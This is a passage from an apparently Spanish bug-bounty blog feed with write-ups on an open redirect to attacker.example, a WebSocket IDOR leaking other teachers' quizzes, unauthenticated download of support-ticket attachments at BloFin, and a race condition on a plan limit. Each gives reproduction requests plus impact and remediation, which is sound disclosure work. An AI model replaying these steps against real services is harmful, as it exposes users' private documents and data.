+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>El flujo de login incluye el parámetro <code>redirect_to</code> para volver a la página solicitada originalmente. Lo habitual es ver valores como <code>/dashboard</code> o rutas relativas. Al cambiarlo por una URL absoluta a otro dominio, la aplicación no mostró ningún aviso ni error: completó el login y redirigió fuera.</p>
+<p>La prueba se hizo con una cuenta propia y un destino externo controlado, para no depender de terceros.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-construir-la-url"><a class="heading-anchor" href="#1-construir-la-url" aria-hidden="true" tabindex="-1">#</a>1. Construir la URL</h3>
+<p>Se parte de la URL de login con un destino externo codificado en el parámetro:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/login/?redirect_to=https%3A%2F%2Fattacker.example</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+</code></pre>
+</div><p>El valor <code>https%3A%2F%2Fattacker.example</code> decodificado es <code>https://attacker.example</code>.</p>
+<h3 id="2-iniciar-sesion"><a class="heading-anchor" href="#2-iniciar-sesion" aria-hidden="true" tabindex="-1">#</a>2. Iniciar sesión</h3>
+<p>Abrir la URL en el navegador e introducir credenciales válidas.</p>
+<h3 id="3-observar-la-redireccion"><a class="heading-anchor" href="#3-observar-la-redireccion" aria-hidden="true" tabindex="-1">#</a>3. Observar la redirección</h3>
+<p>Tras completar correctamente la autenticación, el servidor responde con una redirección hacia la URL indicada:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-meta">HTTP/2</span> <span class="hljs-number">302</span> Found
+<span class="hljs-attribute">Location</span><span class="hljs-punctuation">: </span>https://attacker.example
+</code></pre>
+</div><p>El usuario sale del dominio legítimo con la sesión recién creada y aterriza en una página que no controla la plataforma.</p>
+<p><strong>Comportamiento esperado:</strong> aceptar solo destinos internos o de una lista explícita de dominios permitidos. Por ejemplo, <code>/login/?redirect_to=/dashboard</code> debería funcionar, mientras que un destino externo debería rechazarse o sustituirse por una ruta segura por defecto.</p>
+<p><strong>Comportamiento observado:</strong> cualquier URL externa se acepta como destino tras el login.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>El parámetro <code>redirect_to</code> se usaba directamente en la cabecera <code>Location</code> sin validar el dominio de destino.</li>
+<li>No había lista blanca de destinos permitidos ni restricción a rutas relativas.</li>
+<li>La redirección se producía justo después de autenticarse, el momento en el que la víctima confía más en el sitio.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Enlaces de phishing que empiezan en el dominio legítimo y terminan en un dominio del atacante.</li>
+<li>Mayor credibilidad para páginas de login falsas: la víctima ya se ha autenticado en el sitio real y espera seguir en él.</li>
+<li>Encadenamiento con otras técnicas: robo de credenciales, instalación de malware o recolección de datos.</li>
+<li>Abuso de la confianza que el usuario deposita en el dominio legítimo.</li>
+<li>Impacto medio en confidencialidad e integridad, limitado por la interacción de la víctima.</li>
+</ul>
+<p>Clasificación: <strong>Media</strong> (CVSS 4.0 · 5.1).</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Lista blanca estricta:</strong> aceptar solo destinos internos conocidos o dominios de una allowlist explícita.</li>
+<li><strong>Rutas relativas:</strong> limitar <code>redirect_to</code> a rutas que empiecen por <code>/</code> y no por <code>//</code> ni por esquema.</li>
+<li><strong>Normalización previa:</strong> decodificar y normalizar la URL antes de validarla, y rechazar esquemas como <code>http:</code>, <code>https:</code> o <code>javascript:</code> cuando no correspondan.</li>
+<li><strong>Destino seguro por defecto:</strong> si el valor no es válido, redirigir siempre a una página interna fija.</li>
+<li><strong>Aviso intermedio:</strong> si por diseño hay que salir a un dominio externo, mostrar una página de confirmación indicando que se abandona el sitio.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Los open redirects rara vez se pagan solos, pero son piezas muy útiles en cadenas más grandes. Un parámetro de retorno sin validar convierte cualquier enlace legítimo en una puerta hacia el dominio del atacante. La solución es sencilla: allowlist o rutas relativas, y un destino seguro por defecto.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>IDOR en la carga de quizzes: acceder a los cuestionarios privados de otro profesor</title>
+      <link>https://wbossw.github.io/posts/idor-bac-quizzes-privados/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/idor-bac-quizzes-privados/</guid>
+      <pubDate>Sat, 05 Sep 2026 00:00:00 GMT</pubDate>
+      
+      <description>El mensaje WebSocket que carga un quiz en una sala confiaba en el quiz_id que enviaba el cliente. Cambiando un número, un profesor podía cargar el cuestionario privado de otro y exponer preguntas y respuestas a toda la sala.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>IDOR</category>
+      <category>Broken Access Control</category>
+      <category>WebSocket</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Alta · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La plataforma permite a los profesores crear cuestionarios (quizzes) y cargarlos en una sala para que los participantes los respondan. El aislamiento entre profesores dependía por completo del servidor: el cliente solo enviaba un <code>quiz_id</code> y la aplicación debía comprobar que pertenecía a quien lo cargaba.</p>
+<p>No lo comprobaba. El mensaje WebSocket <code>load_quiz</code> aceptaba cualquier identificador y cargaba en la sala del atacante un cuestionario privado de otro profesor. Una vez dentro de la sala, los participantes veían las preguntas y, según la configuración, también las respuestas.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> plataforma de quizzes en vivo para entornos educativos, con roles de profesor y administrador.</li>
+<li><strong>Endpoint:</strong> <code>/ws/host/ID</code> (canal WebSocket del anfitrión de la sala).</li>
+<li><strong>Autenticación:</strong> sesión de profesor; el WebSocket se autentica con la cookie de la sala.</li>
+<li><strong>Alcance:</strong> dos cuentas de profesor propias y cuestionarios de laboratorio.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Al preparar una sala como profesor, el panel ofrece un botón para cargar uno de tus cuestionarios. Con el proxy abierto, la acción no viajaba por una petición HTTP normal, sino por el WebSocket de la sala:</p>
+<div class="code-block" data-lang="json">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">json</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;action&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;load_quiz&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;quiz_id&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">1466</span><span class="hljs-punctuation">}</span>
+</code></pre>
+</div><p>Ese <code>quiz_id</code> numérico y secuencial era el único dato que identificaba el recurso. No había ningún otro control en el mensaje: ni un token de propiedad, ni una lista de quizzes permitidos. La pregunta era evidente: ¿qué pasa si el número no es mío?</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-preparar-el-escenario"><a class="heading-anchor" href="#1-preparar-el-escenario" aria-hidden="true" tabindex="-1">#</a>1. Preparar el escenario</h3>
+<p>Se crearon dos cuestionarios con la misma cuenta de profesor, con títulos y preguntas distintos. Hacen falta al menos dos: si solo existe uno, la interfaz no permite seleccionar otro.</p>
+<h3 id="2-capturar-el-mensaje"><a class="heading-anchor" href="#2-capturar-el-mensaje" aria-hidden="true" tabindex="-1">#</a>2. Capturar el mensaje</h3>
+<p>Con Burp interceptando el WebSocket, se pulsó <strong>Cargar quiz</strong> sobre el primer cuestionario. El mensaje enviado por el cliente fue:</p>
+<div class="code-block" data-lang="json">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">json</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;action&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;load_quiz&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;quiz_id&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">1466</span><span class="hljs-punctuation">}</span>
+</code></pre>
+</div><h3 id="3-cambiar-el-identificador"><a class="heading-anchor" href="#3-cambiar-el-identificador" aria-hidden="true" tabindex="-1">#</a>3. Cambiar el identificador</h3>
+<p>Se modificó el <code>quiz_id</code> por el de un cuestionario que no pertenecía a la cuenta atacante, por ejemplo <code>1465</code> o un identificador lejano como <code>107</code> para que las preguntas fueran inconfundibles:</p>
+<div class="code-block" data-lang="json">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">json</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;action&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;load_quiz&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;quiz_id&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">1465</span><span class="hljs-punctuation">}</span>
+</code></pre>
+</div><h3 id="4-verificar-el-resultado"><a class="heading-anchor" href="#4-verificar-el-resultado" aria-hidden="true" tabindex="-1">#</a>4. Verificar el resultado</h3>
+<p>El servidor aceptó el mensaje y devolvió el cuestionario ajeno a la sala. Para confirmarlo sin dudas, se abrió una ventana de incógnito, se entró con el enlace de invitación y se inició el quiz: las preguntas y las respuestas eran las del cuestionario de otro profesor, no las del atacante.</p>
+<p><strong>Resultado esperado:</strong> un <code>403 Forbidden</code> o un error equivalente indicando que el usuario no tiene permisos sobre ese <code>quiz_id</code>.</p>
+<p><strong>Resultado obtenido:</strong> el servidor aceptaba el identificador ajeno y lo cargaba en la sala controlada por el atacante.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li>El backend confiaba en el <code>quiz_id</code> enviado por el cliente sin comprobar la propiedad del recurso.</li>
+<li>El identificador era numérico y secuencial, lo que facilitaba probar valores cercanos.</li>
+<li>La sala mostraba el contenido del quiz a todos los participantes, así que la fuga no se limitaba al atacante: cualquiera con el enlace de invitación veía el material privado.</li>
+<li>La interfaz solo mostraba los quizzes propios, pero la autorización real debe vivir en el servidor, no en el desplegable del cliente.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<ul>
+<li>Acceso no autorizado a cuestionarios pertenecientes a otros profesores.</li>
+<li>Carga de cuestionarios privados de terceros en una sala controlada por el atacante.</li>
+<li>Exposición de las preguntas y de las respuestas asociadas a la sala.</li>
+<li>Revelación anticipada de exámenes que otros profesores tenían previsto usar.</li>
+<li>Posible reutilización o manipulación del contenido privado de terceros.</li>
+<li>Pérdida de confidencialidad e impacto en la integridad funcional del recurso.</li>
+</ul>
+<p>Clasificación: <strong>Alta</strong> (CVSS 4.0 · 8.4). El atacante necesita una cuenta de profesor (<code>PR:L</code>), pero el alcance se extiende a otros usuarios y a los participantes de la sala.</p>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Autorización a nivel de objeto:</strong> en cada <code>load_quiz</code>, comprobar en el servidor que el <code>quiz_id</code> pertenece al usuario autenticado o a una organización con permisos explícitos.</li>
+<li><strong>No confiar en el cliente:</strong> que la interfaz solo muestre los quizzes propios es irrelevante si el WebSocket acepta cualquier identificador.</li>
+<li><strong>Identificadores no predecibles:</strong> usar UUID u otro identificador opaco para dificultar la enumeración.</li>
+<li><strong>Registro y limitación:</strong> auditar los intentos de carga fallidos y aplicar rate limiting por sesión.</li>
+<li><strong>Revisar eventos similares:</strong> cualquier acción del WebSocket que reciba un identificador (<code>load_quiz</code>, <code>delete_quiz</code>, <code>start_quiz</code>, etc.) debe pasar por la misma comprobación.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Los WebSockets suelen quedarse fuera de las revisiones de autorización porque no pasan por el proxy como una petición HTTP tradicional. Pero el modelo es el mismo: un mensaje del cliente que referencia un recurso debe validar la propiedad en el servidor. Si el identificador es secuencial y el mensaje no lleva nada más, probar el de al lado cuesta diez segundos.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Broken Access Control en los adjuntos del soporte de BloFin: descargar archivos de otros usuarios sin autenticación</title>
+      <link>https://wbossw.github.io/posts/bac-adjuntos-soporte-blofin/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/bac-adjuntos-soporte-blofin/</guid>
+      <pubDate>Thu, 30 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>El endpoint público que sirve los archivos adjuntos de los tickets de soporte solo necesitaba un fileId. Sin sesión ni comprobación de propiedad, cualquier persona podía descargar documentos e imágenes enviados por otros usuarios.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>API</category>
+      <category>Broken Access Control</category>
+      <category>IDOR</category>
+      <category>BOLA</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Baja · API</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La plataforma de soporte de BloFin permite a los usuarios crear tickets y adjuntar archivos como imágenes, PDF y documentos de texto. Después de subir un adjunto, la aplicación genera una URL pública con un parámetro <code>fileId</code>:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http">https://***.com/uapi/v1/center/public/file/get-file?fileId=&lt;FILE_ID&gt;
+</code></pre>
+</div><p>El endpoint no exigía autenticación, no validaba la sesión y no comprobaba si el solicitante era propietario del archivo ni si tenía acceso al ticket correspondiente. El <code>fileId</code> era el único requisito para recuperar el recurso: con un identificador válido, un atacante no autenticado podía descargar archivos adjuntos de otros usuarios.</p>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>Durante las pruebas de la funcionalidad de soporte se observó que, al crear un ticket y adjuntar un archivo, la respuesta de la aplicación exponía una URL directa al recurso alojado en la API:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/uapi/v1/center/public/file/get-file?fileId=2be1c72ec2d28c8d4bc148c21369b6d1</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+</code></pre>
+</div><p>La URL se podía abrir directamente en el navegador. Al hacerlo desde una ventana privada, sin ninguna cookie de sesión, el servidor devolvía el archivo completo con un código <code>200 OK</code>.</p>
+<p>El endpoint se encuentra bajo la ruta <code>/center/public/</code>, pero esa denominación no debería significar que cualquier archivo sea accesible para cualquiera: los adjuntos pertenecen a tickets privados de soporte y contienen información enviada por el usuario.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-crear-una-cuenta"><a class="heading-anchor" href="#1-crear-una-cuenta" aria-hidden="true" tabindex="-1">#</a>1. Crear una cuenta</h3>
+<p>Registrarse en <code>https://***.com</code> y acceder con una cuenta propia.</p>
+<h3 id="2-crear-un-ticket-de-soporte"><a class="heading-anchor" href="#2-crear-un-ticket-de-soporte" aria-hidden="true" tabindex="-1">#</a>2. Crear un ticket de soporte</h3>
+<p>Ir a la sección de soporte o contacto y crear un ticket nuevo.</p>
+<h3 id="3-adjuntar-un-archivo"><a class="heading-anchor" href="#3-adjuntar-un-archivo" aria-hidden="true" tabindex="-1">#</a>3. Adjuntar un archivo</h3>
+<p>Subir un adjunto al ticket, por ejemplo un PDF, una imagen o un archivo de texto.</p>
+<h3 id="4-observar-la-url-generada"><a class="heading-anchor" href="#4-observar-la-url-generada" aria-hidden="true" tabindex="-1">#</a>4. Observar la URL generada</h3>
+<p>Interceptar la subida y revisar la respuesta. La aplicación devuelve una URL con el <code>fileId</code> del archivo subido:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http">https://***.com/uapi/v1/center/public/file/get-file?fileId=2be1c72ec2d28c8d4bc148c21369b6d1
+</code></pre>
+</div><h3 id="5-abrir-la-url-sin-sesion"><a class="heading-anchor" href="#5-abrir-la-url-sin-sesion" aria-hidden="true" tabindex="-1">#</a>5. Abrir la URL sin sesión</h3>
+<p>Abrir esa dirección en el navegador desde una ventana de incógnito o tras cerrar sesión. El archivo se descarga o se muestra correctamente aunque no haya ninguna cookie de autenticación:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copiar código">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copiar</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/uapi/v1/center/public/file/get-file?fileId=2be1c72ec2d28c8d4bc148c21369b6d1</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+
+<span class="language-http"><span class="hljs-meta">HTTP/2</span> <span class="hljs-number">200</span> OK
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/pdf</span>
+</code></pre>
+</div><h3 id="6-acceder-a-otro-archivo-valido"><a class="heading-anchor" href="#6-acceder-a-otro-archivo-valido" aria-hidden="true" tabindex="-1">#</a>6. Acceder a otro archivo válido</h3>
+<p>Sustituir el <code>fileId</code> por el de otro adjunto subido a un ticket distinto. El endpoint devuelve igualmente el contenido del archivo, sin comprobar que el solicitante sea el propietario ni que tenga permiso sobre el ticket.</p>
+<p><strong>Comportamiento esperado:</strong> exigir una sesión autenticada, verificar que el usuario es propietario del archivo o tiene acceso al ticket, y responder con <code>403</code> o <code>404</code> cuando no se cumple.</p>
+<p><strong>Comportamiento observado:</strong> el <code>fileId</code> actúa como única credencial y cualquier persona puede recuperar el archivo sin autenticación ni autorización.</p>
+<h2 id="por-que-funciono"><a class="heading-anchor" href="#por-que-funciono" aria-hidden="true" tabindex="-1">#</a>¿Por qué funcionó?</h2>
+<ul>
+<li><strong>Endpoint público sin autenticación:</strong> la ruta no comprobaba ninguna sesión ni token de acceso.</li>
+<li><strong>Sin autorización a nivel de objeto:</strong> no se verificaba que el archivo perteneciera al usuario autenticado ni al ticket que estaba consultando.</li>
+<li><strong>El <code>fileId</code> como sustituto de credencial:</strong> conocer el identificador era suficiente para descargar el recurso, aunque el identificador no es un mecanismo de autorización.</li>
+<li><strong>URLs expuestas en respuestas y conversaciones:</strong> el enlace al archivo se genera en la respuesta de subida y puede acabar compartido en mensajes, capturas, historiales o registros.</li>
+<li><strong>Ausencia de controles adicionales:</strong> no había validación de propiedad, tokens firmados ni caducidad de las URLs de descarga.</li>
+</ul>
+<h2 id="impacto"><a class="heading-anchor" href="#impacto" aria-hidden="true" tabindex="-1">#</a>Impacto</h2>
+<p>Un atacante podía acceder a archivos adjuntos de otros usuarios sin necesitar cuenta ni iniciar sesión. Los tickets de soporte suelen contener documentación sensible:</p>
+<ul>
+<li>Capturas de pantalla con información de la cuenta.</li>
+<li>Documentos de verificación de identidad.</li>
+<li>Justificantes de transacciones.</li>
+<li>Datos personales e información privada.</li>
+<li>Comunicaciones internas y otros archivos confidenciales.</li>
+</ul>
+<p>Esto supone una <strong>brecha directa de confidencialidad</strong> sobre contenido subido por los usuarios. El impacto aumenta porque el endpoint es accesible públicamente, no aplica ninguna comprobación de autorización y convierte conversaciones privadas de soporte en recursos potencialmente recuperables por terceros.</p>
+<h3 id="que-podria-hacer-un-atacante"><a class="heading-anchor" href="#que-podria-hacer-un-atacante" aria-hidden="true" tabindex="-1">#</a>Qué podría hacer un atacante</h3>
+<ul>
+<li>Acceder a archivos subidos por otros usuarios mediante identificadores expuestos.</li>
+<li>Recuperar documentos privados adjuntos a tickets de soporte.</li>
+<li>Recopilar información sensible contenida en esos archivos.</li>
+<li>Acceder a pruebas o documentación enviada al servicio de atención al cliente.</li>
+<li>Según el contenido de los archivos, provocar la exposición de datos personales, vulnerar la privacidad o facilitar otros ataques sobre las cuentas afectadas.</li>
+</ul>
+<h2 id="remediacion"><a class="heading-anchor" href="#remediacion" aria-hidden="true" tabindex="-1">#</a>Remediación</h2>
+<ol>
+<li><strong>Exigir autenticación:</strong> el endpoint de descarga debe validar una sesión o un token de acceso válido antes de servir cualquier archivo.</li>
+<li><strong>Autorización a nivel de objeto:</strong> comprobar en cada petición que el usuario puede acceder al ticket al que pertenece el archivo, no solo que el <code>fileId</code> exista.</li>
+<li><strong>URLs firmadas y temporales:</strong> si se necesitan enlaces directos, generarlos con un token HMAC firmado, asociado al usuario y con caducidad corta, en lugar de exponer un identificador permanente.</li>
+<li><strong>Denegar por defecto:</strong> devolver <code>403</code> o <code>404</code> genéricos cuando el usuario no tenga permiso, sin revelar si el archivo existe.</li>
+<li><strong>Identificadores no predecibles:</strong> usar identificadores aleatorios o UUID, aunque la impredecibilidad nunca sustituye a la comprobación de autorización.</li>
+<li><strong>Auditoría y limitación de tasa:</strong> registrar las descargas y aplicar rate limiting para detectar intentos de enumeración.</li>
+<li><strong>Cuidado con la exposición de enlaces:</strong> evitar incluir URLs permanentes en respuestas, registros o referrers que puedan filtrarse fuera de la conversación de soporte.</li>
+</ol>
+<h2 id="lecciones-aprendidas"><a class="heading-anchor" href="#lecciones-aprendidas" aria-hidden="true" tabindex="-1">#</a>Lecciones aprendidas</h2>
+<p>Que una ruta contenga la palabra <code>public</code> no significa que cualquier recurso deba ser público. Un identificador en la URL no es un control de acceso: si el backend no comprueba quién pide el archivo y si tiene permiso para verlo, cualquier identificador filtrado se convierte en una llave. En flujos de soporte, donde se suben documentos de identidad, capturas y justificantes, la autorización a nivel de objeto y las URLs firmadas de corta duración deberían ser obligatorias.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Race condition en la creación de challenges: saltarse el límite de cinco del plan gratuito</title>
+      <link>https://wbossw.github.io/posts/race-condition-limite-challenges/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/posts/race-condition-limite-challenges/</guid>
+      <pubDate>Mon, 06 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>El plan Free solo permite cinco challenges por competición, pero el servidor contaba los existentes y luego insertaba el nuevo en dos pasos separados. Enviando peticiones en paralelo, el límite desaparecía.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Lógica de negocio</category>
+      <category>Race Condition</category>
+      <category>Business Logic</category>
+      <category>CWE-362</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Media · Lógica de negocio</dc:subject>
+      <content:encoded><![CDATA[<h2 id="resumen-ejecutivo"><a class="heading-anchor" href="#resumen-ejecutivo" aria-hidden="true" tabindex="-1">#</a>Resumen ejecutivo</h2>
+<p>La plataforma de competiciones CTF limita el plan gratuito a <strong>cinco challenges por competición</strong>. La comprobación del límite y la creación del nuevo challenge ocurrían en dos operaciones separadas: el servidor contaba los challenges existentes, veía que había hueco y después insertaba el registro.</p>
+<p>Ese hueco entre contar e insertar es explotable. Enviando varias peticiones de creación a la vez, todas leen el mismo recuento y todas pasan la validación. El resultado: una competición del plan gratuito con más challenges de los permitidos.</p>
+<h2 id="contexto"><a class="heading-anchor" href="#contexto" aria-hidden="true" tabindex="-1">#</a>Contexto</h2>
+<ul>
+<li><strong>Objetivo:</strong> plataforma para organizar competiciones CTF, con planes Free y de pago.</li>
+<li><strong>Endpoint:</strong> <code>/app</code> (panel de administración de la competición, acción de creación de challenges).</li>
+<li><strong>Autenticación:</strong> cuenta de usuario con una competición creada en plan gratuito.</li>
+<li><strong>Alcance:</strong> competiciones y challenges de prueba propios.</li>
+</ul>
+<h2 id="reconocimiento"><a class="heading-anchor" href="#reconocimiento" aria-hidden="true" tabindex="-1">#</a>Reconocimiento</h2>
+<p>El panel de administración indica claramente la restricción del plan: cinco challenges como máximo. Al crear challenges de forma normal, el sexto intento se rechaza con un mensaje de límite alcanzado.</p>
+<p>La pregunta era cómo se aplicaba esa comprobación. Interceptando la creación de un challenge se observó que la petición solo enviaba los datos del challenge; el recuento y la validación ocurrían en el servidor. Si esa validación no era atómica con la inserción, dos peticiones simultáneas podían leer el mismo estado.</p>
+<p>Se preparó una competición de prueba con cuatro challenges creados y se envió la creación del quinto junto con varias copias más, todas a la vez.</p>
+<h2 id="prueba-de-concepto"><a class="heading-anchor" href="#prueba-de-concepto" aria-hidden="true" tabindex="-1">#</a>Prueba de concepto</h2>
+<h3 id="1-preparar-la-competicion"><a class="heading-anchor" href="#1-preparar-la-competicion" aria-hidden="true" tabindex="-1">#</a>1. Preparar la competición</h3>
+<p>Crear una competición con el plan gratuito y acceder a su panel de administración.</p>
+<h3 id="2-acercarse-al-limite"><a class="heading-anchor" href="#2-acercarse-al-limite" aria-hidden="true" tabindex="-1">#</a>2. Acercarse al límite</h3>
+<p>Crear challenges hasta tener cuatro (uno por debajo del máximo). Así cualquier petición concurrente que lea el recuento verá hueco disponible.</p>
+<h3 id="3-interceptar-la-creacion"><a class="heading-anchor" href="#3-interceptar-la-creacion" aria-hidden="true" tabindex="-1">#</a>3. Interceptar la creación</h3>
